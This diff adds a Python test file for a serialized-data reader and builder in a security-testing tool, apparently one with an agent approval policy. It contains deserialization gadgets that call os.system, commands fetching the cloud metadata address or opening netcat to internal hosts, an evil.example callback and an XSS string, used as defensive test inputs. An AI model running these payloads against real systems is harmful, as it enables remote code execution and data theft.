@@ -1,0 +1,457 @@
+"""Serialized objects are read, edited and built as text and never loaded; an agent's rules see what is inside them."""
+from __future__ import annotations
+
+import ast
+import base64
+import datetime
+import gzip
+import json
+import pickle
+import shutil
+import subprocess
+import time
+import types
+from pathlib import Path
+from urllib.parse import quote, quote_plus, unquote_plus
+
+import pytest
+
+from blackwall import mcp_server, serialized
+from blackwall.agentpolicy import conduct
+from blackwall.serialized import SerialError, build, inner, read
+from blackwall.web import oast_routes
+from test_agent_policy import _audit, _set_policy, scope  # noqa: F401
+from test_hunt_ui import _page
+
+USER = 'O:4:"User":4:{s:4:"name";s:5:"çağ";s:8:"\0User\0pin";i:7;s:8:"\0*\0admin";b:0;s:4:"list";a:2:{i:0;d:0.10;s:1:"k";N;}}'.replace(
+    's:8:"\0User\0pin"', 's:9:"\0User\0pin"')
+JAVA = b"\xac\xed\0\5sr\0\x11java.util.HashMap" + b"\x05\x07\xda\xc1\xc3\x16\x60\xd1\3\0\2F\0\nloadFactorI\0\tthresholdxp"
+DOTNET = (b"\0\1\0\0\0\xff\xff\xff\xff\1\0\0\0\0\0\0\0\x0c\2\0\0\0\x21App.Data, Version=1.0.0.0, Cultur\5\1\0\0\0\x0dApp.Data.User"
+          b"\1\0\0\0\2Id\0\x08\2\0\0\0\1\0\0\0\x0b")
+RUBY = base64.b64decode("BAhbCG86CEZvbwY6B0BhewY6BmJpBm86C006OkJhcgY7BnsGOwdpBmMLU3RyaW5n")
+
+
+def _b64(b) -> str:
+    return base64.b64encode(b if isinstance(b, bytes) else b.encode()).decode()
+
+
+def _rows(d) -> dict:
+    return {tuple(r["path"]): r for r in d["rows"]}
+
+
+# -- nothing is loaded --------------------------------------------------------------------------------
+class _Touches:
+    def __init__(self, path):
+        self.path = path
+
+    def __reduce__(self):
+        return Path.touch, (self.path,)
+
+
+@pytest.mark.parametrize("protocol", range(pickle.HIGHEST_PROTOCOL + 1))
+def test_reading_a_pickle_does_not_run_it(tmp_path, protocol):
+    mark = tmp_path / "ran"
+    data = pickle.dumps(_Touches(mark), protocol)
+    d = read(_b64(data))
+    assert d["format"] == "pickle" and any("touch" in c["callable"] for c in d["calls"]) and [n["code"] for n in d["notes"]] == ["calls"]
+    inner(_b64(data))
+    assert not mark.exists()
+    pickle.loads(data)              # it would have: the test is about the reader, not about a pickle that does nothing
+    assert mark.exists()
+
+
+def test_the_module_has_no_way_to_load_anything():
+    tree = ast.parse(Path(serialized.__file__).read_text("utf-8"))
+    imported = {a.name.partition(".")[0] for n in ast.walk(tree) if isinstance(n, ast.Import) for a in n.names} \
+        | {(n.module or "").partition(".")[0] for n in ast.walk(tree) if isinstance(n, ast.ImportFrom)}
+    assert not imported & {"pickle", "_pickle", "marshal", "yaml", "shelve", "importlib", "subprocess", "os", "socket", "copyreg"}
+    called = {n.func.id for n in ast.walk(tree) if isinstance(n, ast.Call) and isinstance(n.func, ast.Name)}
+    assert not called & {"eval", "exec", "compile", "__import__"}
+
+
+# -- recognising and reading ---------------------------------------------------------------------------
+def test_php_is_read_as_a_tree():
+    d = read(USER)
+    rows = _rows(d)
+    assert d["format"] == "php" and d["classes"] == ["User"] and not d["layers"]
+    assert rows["name",]["value"] == "çağ" and rows["name",]["bytes"] == 5
+    assert rows["pin",]["visibility"] == "private" and rows["admin",] == {
+        "path": ["admin"], "name": "admin", "type": "bool", "visibility": "protected", "value": "false"}
+    assert rows["list", "0"]["value"] == "0.10" and rows["list", "k"]["type"] == "null"
+
+
+@pytest.mark.parametrize("wrap, layers", [
+    (_b64, ["base64"]), (lambda s: quote(s, safe=""), ["url"]), (lambda s: quote(_b64(s), safe=""), None),
+    (lambda s: base64.urlsafe_b64encode(gzip.compress(s.encode())).decode().rstrip("="), None), (lambda s: quote_plus(s + " "), None)])
+def test_wrappings_are_taken_off_and_put_back(wrap, layers):
+    d = read(wrap(USER), [{"path": ["admin"], "value": True}])
+    assert layers in (None, d["layers"]) and d["layers"]
+    again = read(d["forms"]["wrapped"])
+    assert again["layers"] == d["layers"] and _rows(again)["admin",]["value"] == "true"
+
+
+def test_a_plus_is_a_space_unless_spaces_are_written_otherwise():
+    assert _rows(read(quote_plus('a:1:{i:0;s:3:"a b";}')))["0",]["value"] == "a b"
+    assert _rows(read(quote('a:1:{i:0;s:5:"a+b c";}', safe="+")))["0",]["value"] == "a+b c"
+    java = _b64(JAVA + b"\xfb\xef\xbe" * 3)
+    assert "+" in java and read(java.replace("=", "%3D") + "%0A")["size"] == len(JAVA) + 9
+
+
+def test_pickles_of_every_protocol_show_their_content():
+    value = {"user": "wiener", "when": datetime.date(2020, 1, 2), "n": [1, 2.5, None, True]}
+    for protocol in range(pickle.HIGHEST_PROTOCOL + 1):
+        d = read(_b64(pickle.dumps(value, protocol)))
+        rows = _rows(d)
+        assert rows["user",]["value"] == "wiener" and rows["when",]["class"] == "datetime.date" and rows["n", "3"]["value"] == "true"
+        assert "datetime.date" in d["classes"] and d["version"] == f"protocol {protocol if protocol > 1 else 0}" and not d["error"]
+
+
+@pytest.mark.parametrize("data, fmt, name", [
+    (JAVA, "java", "java.util.HashMap"), (DOTNET, "dotnet", "App.Data.User"), (b"\xff\1\x32" + bytes([len(DOTNET)]) + DOTNET, "viewstate", "App.Data.User"),
+    (RUBY, "ruby", "M::Bar"), (b'{"a":"_$$ND_FUNC$$_function(){return 1}()"}', "node", None),
+    (b"user: !!python/object:app.User\n  name: x\n", "yaml", "!!python/object:app.User"),
+    (b"- !ruby/object:Gem::Installer\n  i: x\n", "yaml", "!ruby/object:Gem::Installer"),
+    (b"!!javax.script.ScriptEngineManager []", "yaml", "!!javax.script.ScriptEngineManager")])
+def test_the_other_formats_are_recognised_with_their_class_names(data, fmt, name):
+    d = read(_b64(data))
+    assert d["format"] == fmt and d["layers"] == ["base64"] and (name is None or name in d["classes"])
+    if fmt == "node":
+        assert _rows(d)["a",]["type"] == "function" and _rows(d)["a",]["called"]
+    with pytest.raises(SerialError, match="only PHP serialize can be edited"):
+        read(_b64(data), [{"path": [], "value": 1}])
+
+
+@pytest.mark.parametrize("text", ["", "hello", "password1234", '{"a": 1}', "eyJhbGciOiJIUzI1NiJ9", "a: b", "user: !!python/str x", "c.", "100%", "%%%", "(((", "//79"])
+def test_ordinary_text_is_not_taken_for_serialized_data(text):
+    with pytest.raises(SerialError, match="no serialized data"):
+        read(text)
+    assert inner(text) == ([], True)
+
+
+# -- broken and huge input ------------------------------------------------------------------------------
+def test_broken_input_never_raises_anything_else():
+    samples = [USER.encode(), pickle.dumps({"a": [datetime.date(2020, 1, 1)] * 3}, 2), pickle.dumps([_Touches("x")], 0), JAVA, DOTNET, RUBY]
+    for raw in samples:
+        for cut in range(len(raw)):
+            for data in (raw[:cut], raw[:cut] + b"\xff" + raw[cut + 1:], raw[:cut] + b"9" + raw[cut:]):
+                try:
+                    json.dumps(read(_b64(data)))
+                except SerialError as exc:
+                    assert exc.tr
+                inner(data)
+
+
+def test_a_wrong_length_is_named_with_its_place():
+    d = read('O:4:"User":1:{s:4:"name";s:9:"x";}')
+    assert "at byte" in d["error"] and "length 9" in d["error"] and "9 uzunluğu" in d["error_tr"] and d["classes"] == ["User"] and not d["rows"]
+
+
+def test_a_pickle_that_breaks_after_its_call_still_shows_the_call():
+    d = read(_b64(b"cos\nsystem\n(S'id'\ntR\xff"))
+    assert d["error"] and d["calls"] == [{"callable": "os.system", "args": ["id"]}]
+
+
+@pytest.mark.parametrize("make", [
+    lambda: "a:1:{i:0;" * 100_000, lambda: "a:999999999:{", lambda: "a:30000:{" + "".join(f"i:{i};N;" for i in range(30_000)) + "}",
+    lambda: _b64(gzip.compress(b"a" * 50_000_000)), lambda: _b64(b"\x80\x02" + b"(" * 700_000), lambda: _b64(b"\x80\x04]\x94" + b"h\0" * 300_000 + b"."),
+    lambda: "[" * 900_000, lambda: "%25" * 300_000, lambda: "x" * (serialized.MAX_INPUT + 1), lambda: '{"a":"_$$ND_FUNC$$_",' + '"b":[' * 5000,
+    lambda: 'i:' + '9' * 100_000 + ';', lambda: _b64(b"\x80\x02\x8b\xff\xff\x07\0" + b"\x11" * 524287 + b".")])
+def test_huge_input_ends_soon_and_stays_small(make):
+    text, start = make(), time.monotonic()
+    try:
+        assert len(json.dumps(read(text))) < 8_000_000
+    except SerialError:
+        pass
+    inner(text)
+    assert time.monotonic() - start < 10
+
+
+def test_a_pickle_that_grows_when_it_is_drawn_is_cut():
+    bomb = b"\x80\x04]\x94" + b"".join(b"](" + b"h%c" % n * 10 + b"e\x94" for n in range(20)) + b"."        # 10^20 values
+    d = read(_b64(bomb))
+    assert len(d["rows"]) == serialized.MAX_ROWS and d["rows_left_out"]
+    itself = []
+    itself.append(itself)
+    assert read(_b64(pickle.dumps(itself)))["rows"][-1]["value"] == "(a value that holds itself)"
+
+
+# -- editing --------------------------------------------------------------------------------------------
+@pytest.mark.parametrize("raw", [
+    USER, "N;", "b:1;", "i:-5;", "d:1.0E+25;", 'E:11:"Suit:Hearts";', 'C:3:"Abc":5:{x:"y}}', 'S:2:"\\41b";', 'O:+4:"User":0:{}',
+    'a:3:{i:0;O:1:"A":0:{}i:1;r:2;i:2;R:3;}', "i:1;tail"])
+def test_what_is_not_edited_stays_byte_for_byte(raw):
+    root, rest = serialized._php_read(raw.encode())
+    assert serialized._php_write(root) + rest == raw.encode()
+
+
+def test_edits_correct_lengths_and_counts_with_multibyte_text():
+    d = read(USER, [
+        {"path": ["admin"], "type": "bool", "value": "true"}, {"path": ["name"], "value": "şifreli 😀"}, {"path": ["pin"], "type": "string", "value": "7"},
+        {"path": ["list", "yeni"], "value": [1, {"@class": "B", "protected:é": None}]}, {"path": ["role"], "value": "x", "visibility": "protected"},
+        {"path": ["list", "0"], "remove": True}, {"path": [], "class_name": "Yönetici"}])
+    assert d["edited"] == ["changed", "changed", "changed", "added", "added", "removed", "renamed"]
+    assert d["forms"]["raw"] == (
+        'O:9:"Yönetici":5:{s:4:"name";s:13:"şifreli 😀";s:14:"\0Yönetici\0pin";s:1:"7";s:8:"\0*\0admin";b:1;s:4:"list";a:2:{s:1:"k";N;'
+        's:4:"yeni";a:2:{i:0;i:1;i:1;O:1:"B":1:{s:5:"\0*\0é";N;}}}s:7:"\0*\0role";s:1:"x";}')
+    assert base64.b64decode(d["forms"]["base64"]).decode() == unquote_plus(d["forms"]["url"]) == d["forms"]["raw"]
+
+
+def test_references_follow_their_value():
+    raw = 'a:3:{s:1:"x";a:0:{}s:1:"o";O:1:"A":0:{}s:1:"r";R:3;}'
+    assert read(raw, [{"path": ["x", "0"], "value": 1}])["forms"]["raw"].endswith("R:4;}")
+    with pytest.raises(SerialError, match="reference"):
+        read(raw, [{"path": ["o"], "remove": True}])
+
+
+@pytest.mark.parametrize("edit, why", [
+    ({"path": ["nope", "x"], "value": 1}, "no field at nope"), ({"path": ["nope"], "remove": True}, "no field"), ({"path": ["name", "x"], "value": 1}, "holds no fields"),
+    ({"path": ["pin"], "type": "int", "value": "x"}, "no int"), ({"path": ["pin"], "value": 1 << 63}, "64 bits"), ({"path": [], "remove": True}, "outermost"),
+    ({"path": ["list"], "class_name": "X"}, "only an object"), ({"path": [], "class_name": 'A":0:{}'}, "not a PHP class name"), ({"path": ["a"], "type": "json", "value": "{"}, "no json")])
+def test_an_edit_that_cannot_be_done_says_why(edit, why):
+    with pytest.raises(SerialError, match=why):
+        read(USER, [edit])
+
+
+def test_two_fields_of_one_name_need_the_exact_path():
+    raw = 'O:1:"B":2:{s:1:"x";i:1;s:4:"\0A\0x";i:2;}'
+    paths = [r["path"] for r in read(raw)["rows"][1:]]
+    assert paths == [["x"], ["\0A\0x"]] and read(raw)["rows"][2]["declared_by"] == "A"
+    assert read(raw, [{"path": paths[1], "value": 9}])["forms"]["raw"].endswith("i:1;s:4:\"\0A\0x\";i:9;}")
+
+
+# -- building --------------------------------------------------------------------------------------------
+def test_a_built_php_object():
+    out = build("php", class_name="App\\Log", fields={"file": "é", "private:x": True, "protected:y": 1.0, "o": {"@class": "B"}, "a": [None]})
+    assert out["forms"]["raw"] == ('O:7:"App\\Log":5:{s:4:"file";s:2:"é";s:10:"\0App\\Log\0x";b:1;s:4:"\0*\0y";d:1;s:1:"o";O:1:"B":0:{}s:1:"a";a:1:{i:0;N;}}')
+    assert "proof" not in out and read(out["forms"]["url"])["classes"] == ["App\\Log", "B"]
+
+
+def test_a_built_pickle_loads_as_it_says(monkeypatch):
+    """Loaded in this test only, with the functions replaced."""
+    import os
+    import socket
+    got = []
+    monkeypatch.setattr(time, "sleep", lambda s: got.append(("sleep", s)))
+    monkeypatch.setattr(socket, "gethostbyname", lambda h: got.append(("name", h)))
+    monkeypatch.setattr(os, "system", lambda c: got.append(("command", c)))
+    command = "id; echo 'é\\n😀' \n # \\u0041"
+    for kw in ({"proof": "delay", "seconds": 4}, {"proof": "callback", "callback": "https://abc.oast.pro/x"}, {"proof": "command", "command": command}):
+        raw = build("pickle", **kw)["forms"]["raw"]
+        assert raw.isascii() and pickle.loads(raw.encode()) is None
+    assert got == [("sleep", 4), ("name", "abc.oast.pro"), ("command", command)]
+
+
+def test_built_yaml_loads_as_it_says(monkeypatch):
+    yaml = pytest.importorskip("yaml")
+    import os
+    got = []
+    monkeypatch.setattr(os, "system", got.append)
+    command = 'id "a" \\ é😀\n#'
+    yaml.load(build("yaml", proof="command", command=command)["forms"]["raw"], yaml.UnsafeLoader)
+    assert got == [command]
+
+
+def test_built_node_data_runs_as_node_serialize_runs_it():
+    if not shutil.which("node"):
+        pytest.skip("node is not installed")
+    raw = [build("node", fields={"user": "a"}, **kw)["forms"]["raw"] for kw in (
+        {"seconds": 0}, {"proof": "command", "command": "echo 'a\"b'"})]
+    js = ("const m='_$$ND_FUNC$$_';console.log(JSON.stringify(JSON.parse(process.argv[1]).map(r=>{const o=JSON.parse(r);"
+          "return [o.user, eval('('+o.x.substring(m.length)+')')]})))")        # what node-serialize's unserialize() does
+    out = subprocess.run(["node", "-e", js, json.dumps(raw)], capture_output=True, text=True, timeout=30)
+    assert out.returncode == 0, out.stderr
+    assert json.loads(out.stdout) == [["a", None], ["a", 'a"b\n']]
+
+
+@pytest.mark.parametrize("fmt, kw, why", [
+    ("java", {}, "Only recognised here"), ("dotnet", {}, "tool of your own"), ("x", {}, "cannot build"), ("pickle", {"seconds": 21}, "0 to 20"), ("pickle", {"proof": "x"}, "proof must be"),
+    ("yaml", {"proof": "command"}, "1 to 4000"), ("node", {"proof": "callback", "callback": "a'b.com"}, "OAST host"), ("php", {}, "class name"), ("pickle", {"fields": {"a": 1}}, "fields are for")])
+def test_what_cannot_be_built_says_why(fmt, kw, why):
+    with pytest.raises(SerialError, match=why):
+        build(fmt, **kw)
+
+
+# -- routes and tools ------------------------------------------------------------------------------------
+@pytest.fixture
+def agent(agent_api, scope):  # noqa: F811
+    _set_policy(agent_api, approval={"password_guess_threshold": 3})
+    return agent_api
+
+
+@pytest.fixture
+def oast(monkeypatch):
+    def session(*urls):
+        monkeypatch.setitem(oast_routes.OAST_STATE, "client", types.SimpleNamespace(correlation_id="c"))
+        monkeypatch.setitem(oast_routes.OAST_STATE, "urls", [
+            {"url": u, "label": u.split(".")[0], "note": "", "hits": 0, "plain": True, "created_at": 0} for u in urls])
+    monkeypatch.setitem(oast_routes.OAST_STATE, "client", None)
+    return session
+
+
+def test_routes_for_a_person(api, oast):
+    d = api.post("/api/serialized/read", json={"input": USER, "edits": [{"path": ["admin"], "value": True}]}).json()
+    assert d["edited"] == ["changed"] and "b:1;" in d["forms"]["raw"]
+    r = api.post("/api/serialized/read", json={"input": "hello"})
+    assert r.status_code == 400 and r.json()["detail"].startswith("serileştirilmiş veri tanınmadı")
+    r = api.post("/api/serialized/read", json={"input": "hello"}, headers={"Accept-Language": "en"})
+    assert r.json()["detail"].startswith("no serialized data")
+    assert api.post("/api/serialized/build", json={"format": "pickle", "proof": "callback"}).status_code == 400
+    oast("one.oast.pro", "two.oast.pro")
+    assert api.post("/api/serialized/build", json={"format": "pickle", "proof": "callback"}).json()["callback"] == "two.oast.pro"
+    assert api.post("/api/serialized/build", json={"format": "yaml", "proof": "callback", "callback": "mine.example"}).status_code == 200
+
+
+def test_an_agent_reads_and_builds_and_sends_nothing(agent, scope, oast):  # noqa: F811
+    sent = len(scope.requests)
+    assert agent.post("/api/serialized/read", json={"input": USER}).status_code == 200
+    r = agent.post("/api/serialized/build", json={"format": "pickle", "proof": "command", "command": "id"})
+    assert r.status_code == 200 and "cos\nsystem" in r.json()["forms"]["raw"]
+    row = next(a for a in _audit(agent) if a["tool"] == "serialized_build")
+    assert row["summary"]["command"] == "id" and row["requests"] == 0 and len(scope.requests) == sent
+    # a callback only to the running session
+    oast("one.oast.pro")
+    assert agent.post("/api/serialized/build", json={"format": "yaml", "proof": "callback", "callback": "ONE.oast.pro"}).status_code == 200
+    r = agent.post("/api/serialized/build", json={"format": "yaml", "proof": "callback", "callback": "evil.example"})
+    assert r.status_code == 400 and "check_oast" in r.json()["detail"]
+
+
+@pytest.mark.parametrize("path, body", [
+    ("build", {"format": "pickle", "proof": "command", "command": "curl http://169.254.169.254/latest"}),
+    ("build", {"format": "node", "proof": "command", "command": "nc 10.0.0.5 80"}),
+    ("build", {"format": "php", "class_name": "A", "fields": {"o": {"url": "http://10.0.0.5/"}}}),
+    ("build", {"format": "php", "class_name": "A", "fields": {"x": _b64("cos\nsystem\n(S'curl 10.0.0.5'\ntR.")}}),
+    ("read", {"input": USER, "edits": [{"path": ["name"], "value": "http://10.0.0.5/"}]})])
+def test_an_internal_address_asks_already_when_it_is_put_in(agent, path, body):
+    r = agent.post(f"/api/serialized/{path}", json=body)
+    assert r.status_code == 428 and "INTERNAL ADDRESS" in _audit(agent)[0]["reason"] + json.dumps(agent.human.get("/api/agent/approvals").json())
+    _set_policy(agent, approval={"internal_address": "deny"})
+    assert agent.post(f"/api/serialized/{path}", json=body).status_code == 403
+
+
+COMMAND = "curl http://10.0.0.5:8080/x"
+
+
+@pytest.mark.parametrize("wrap", [
+    lambda: build("pickle", proof="command", command=COMMAND)["forms"]["base64"], lambda: _b64(build("yaml", proof="command", command=COMMAND)["forms"]["raw"]),
+    lambda: build("node", proof="command", command=COMMAND)["forms"]["base64url"], lambda: _b64(gzip.compress(pickle.dumps({"a": COMMAND}))),
+    lambda: _b64(pickle.dumps([COMMAND], 4)), lambda: build("php", class_name="A", fields={"private:u": COMMAND})["forms"]["base64"],
+    lambda: _b64(f'O:1:"A":9:{{s:1:"u";s:{len(COMMAND)}:"{COMMAND}";'), lambda: _b64(JAVA + b"t\0" + bytes([len(COMMAND)]) + COMMAND.encode()),
+    lambda: _b64(b"\xff\1\5" + bytes([len(COMMAND)]) + COMMAND.encode()), lambda: _b64(b'\4\x08I"' + bytes([len(COMMAND) + 5]) + COMMAND.encode()),
+    lambda: _b64(b"cos\nsystem\n(S'" + COMMAND.encode() + b"'\ntR\xff\xff"),
+    lambda: build("php", class_name="A", fields={"d": build("pickle", proof="command", command=COMMAND)["forms"]["base64"]})["forms"]["base64"]])
+@pytest.mark.parametrize("place", ["query", "form", "json", "cookie", "header", "body", "path"])
+def test_an_internal_address_inside_serialized_data_is_seen_when_it_is_sent(wrap, place):
+    v = wrap()
+    q = quote(v, safe="")
+    url, headers, body = {
+        "query": (f"/?d={q}", [], b""), "form": ("/", [("Content-Type", "application/x-www-form-urlencoded")], f"a=1&d={q}".encode()),
+        "json": ("/", [("Content-Type", "application/json")], json.dumps({"d": v}).encode()), "cookie": ("/", [("Cookie", f"a=1; d={q}")], b""),
+        "header": ("/", [("X-Data", v)], b""), "path": (f"/x/{base64.urlsafe_b64encode(base64.b64decode(v + '==', b'-_' if '_' in v or '-' in v else None)).decode()}", [], b""),
+        "body": ("/", [("Content-Type", "application/octet-stream")], base64.b64decode(v + "==", b"-_" if "_" in v or "-" in v else None))}[place]
+    fact = {"found": conduct.inspect("POST", "http://app.test:80", ("http://app.test" + url, headers, body)), "connect": "http://app.test:80"}
+    assert "10.0.0.5" in "".join(conduct.internal([fact]))
+
+
+def test_a_harmless_object_is_sent_without_a_question(agent, scope):  # noqa: F811
+    for form in build("pickle", seconds=5)["forms"].values():
+        assert agent.post("/api/repeater/send", json={"method": "GET", "url": f"{scope.origin}/", "headers": [["Cookie", f"s={quote(form)}"]]}).status_code == 200
+    bad = build("pickle", proof="command", command="curl http://10.1.2.3/")["forms"]["base64"]
+    r = agent.post("/api/repeater/send", json={"method": "GET", "url": f"{scope.origin}/", "headers": [["Cookie", f"s={quote(bad)}"]]})
+    assert r.status_code == 428
+
+
+def test_passwords_in_serialized_data_count_as_guesses(agent, scope):  # noqa: F811
+    def login(n):
+        v = build("php", class_name="Login", fields={"user": "a", "private:password": f"pw{n}"})["forms"]["base64"]
+        return agent.post("/api/repeater/send", json={"method": "GET", "url": f"{scope.origin}/login", "headers": [["Cookie", f"s={quote(v)}"]]}).status_code
+    assert [login(n) for n in (1, 2, 3, 1, 4)] == [200, 200, 200, 200, 428]
+
+
+def test_what_unpacks_to_too_much_is_not_taken_as_read():
+    v = _b64(gzip.compress(b"a" * 3_000_000))
+    assert conduct.inspect("GET", "http://app.test:80", (f"http://app.test/?d={quote(v)}", [], b"")).unread
+
+
+def test_a_large_viewstate_asks_nothing():
+    label = b"\5\x1fProduct No. 1: 12.50 EUR / piece."
+    v = _b64(b"\xff\1" + label * 6000 + b"\5\x14http://shop.example/" + b"\x32\x40System.Web, Version=10.0.0.0, Culture=neutral")
+    found = conduct.inspect("POST", "http://app.test:80", ("http://app.test/", [], f"__VIEWSTATE={quote(v)}&a=1".encode()))
+    assert not found.unread and not found.changes and not conduct.internal([{"found": found, "connect": "http://app.test:80"}])
+
+
+def test_objects_deep_inside_each_other_are_not_taken_as_read():
+    v = "x"
+    for _ in range(5):
+        v = build("php", class_name="A", fields={"a": v})["forms"]["base64"]
+    assert conduct.inspect("GET", "http://app.test:80", (f"http://app.test/?d={quote(v)}", [], b"")).unread
+
+
+def test_many_requests_are_judged_quickly():
+    seen, start = conduct.Seen(), time.monotonic()
+    for n in range(3000):
+        v = build("pickle", proof="command", command=f"id {n}")["forms"]["base64"]
+        conduct.inspect("GET", "http://app.test:80", (f"http://app.test/?d={quote(v)}", [], b""), seen)
+    assert time.monotonic() - start < 10
+
+
+def test_mcp_tools(agent_api, monkeypatch):
+    class Client:
+        def __enter__(self):
+            return agent_api
+
+        def __exit__(self, *_):
+            pass
+    from blackwall.mcp_tools import engine
+    monkeypatch.setattr(engine, "_check_blackwall_running", lambda: None)
+    monkeypatch.setattr(engine, "_client", Client)
+    d = mcp_server.serialized_read(USER, [{"path": ["admin"], "value": True}], max_rows=2)
+    assert len(d["rows"]) == 2 and d["rows_left_out"] and "b:1;" in d["forms"]["raw"]
+    assert mcp_server.serialized_read(_b64(JAVA))["notes"][0].startswith("Only recognised")
+    assert mcp_server.serialized_build("pickle", seconds=0)["forms"]["raw"] == "ctime\nsleep\n(I0\ntR."
+    agent_api.cookies.set("lang", "en")             # as the MCP server's client does
+    with pytest.raises(RuntimeError, match="cannot build 'java'"):
+        mcp_server.serialized_build("java")
+
+
+# -- the screen --------------------------------------------------------------------------------------------
+def _screen(main: str):
+    return _page("const answers = " + json.dumps({"read": read(USER), "edit": read(USER, [{"path": ["admin"], "value": True}]),
+                                                  "evil": read('a:1:{s:28:"<img src=x onerror=alert(1)>";s:9:"<b>hi</b>";}'),
+                                                  "built": build("pickle")}) + ";" + main)
+
+
+def test_ui_reads_selects_and_edits_a_php_field():
+    out = _screen("""engine = (m, u, b) => u.endsWith("/read") ? (b.edits.length ? answers.edit : answers.read) : undefined;
+      $("#ser-input").value = "x"; await $("#ser-read").onclick(); const rows = $("#ser-rows").children;
+      const shown = rows.map((tr) => tr.children.map((c) => c.textContent));
+      rows[3].onclick(); const picked = [$("#ser-type").value, $("#ser-value").value, $("#ser-add").disabled, $("#ser-class").disabled];
+      $("#ser-value").value = "true"; await $("#ser-set").onclick();
+      const last = calls.filter((c) => c.url.endsWith("/read")).pop().body;
+      $("#ser-input").oninput();
+      done([shown, picked, last, $("#ser-input").value, $("#ser-forms").textContent, $("#ser-view").hidden]);""")
+    shown, picked, last, box, forms, hidden = out
+    assert shown[0] == ["(outermost)", "object User (4)", ""] and shown[3] == ["admin", "protected bool", "false"]
+    assert picked == ["bool", "false", True, True]
+    assert last == {"input": "x", "edits": [{"path": ["admin"], "type": "bool", "value": "true"}]}
+    assert box.startswith("O%3A4") and "Base64url" in forms and hidden       # (raw holds a NUL: the box takes the URL form)
+
+
+def test_ui_shows_the_target_s_text_as_text():
+    out = _screen("""engine = (m, u) => u.endsWith("/read") ? answers.evil : undefined;
+      $("#ser-input").value = "x"; await $("#ser-read").onclick();
+      const cells = $("#ser-rows").children[1].children; done(cells.map((c) => [c.textContent, c.children.length]));""")
+    assert out[0] == ["<img src=x onerror=alert(1)>", 0] and out[2] == ["<b>hi</b>", 0]
+    app = (Path(serialized.__file__).parent / "web" / "static" / "app.js").read_text("utf-8")
+    part = app[app.index("// ---- Serialized data"):app.index("// ---- JWT ---")]
+    assert "innerHTML" not in part and "insertAdjacentHTML" not in part
+
+
+def test_ui_builds_and_says_what_is_wrong():
+    out = _screen("""engine = (m, u) => u.endsWith("/build") ? answers.built : undefined;
+      $("#ser-b-format").value = "pickle"; $("#ser-b-proof").value = "delay"; $("#ser-b-format").onchange();
+      const hidden = ["class", "proof", "seconds", "callback", "command", "fieldbox"].map((k) => $("#ser-b-" + k).hidden);
+      $("#ser-b-seconds").value = "2h"; await $("#ser-build").onclick(); const bad = $("#ser-b-state").textContent;
+      $("#ser-b-seconds").value = "5"; await $("#ser-build").onclick(); const raw = $("#ser-b-forms").textContent;
+      $("#ser-b-format").value = "php"; $("#ser-b-fields").value = '{"id":9007199254740993}'; await $("#ser-build").onclick();
+      done([hidden, bad, raw, calls.pop().raw]);""")
+    assert out[0] == [True, False, False, True, True, True] and "whole number" in out[1] and "ctime" in out[2] and "9007199254740993" in out[3]
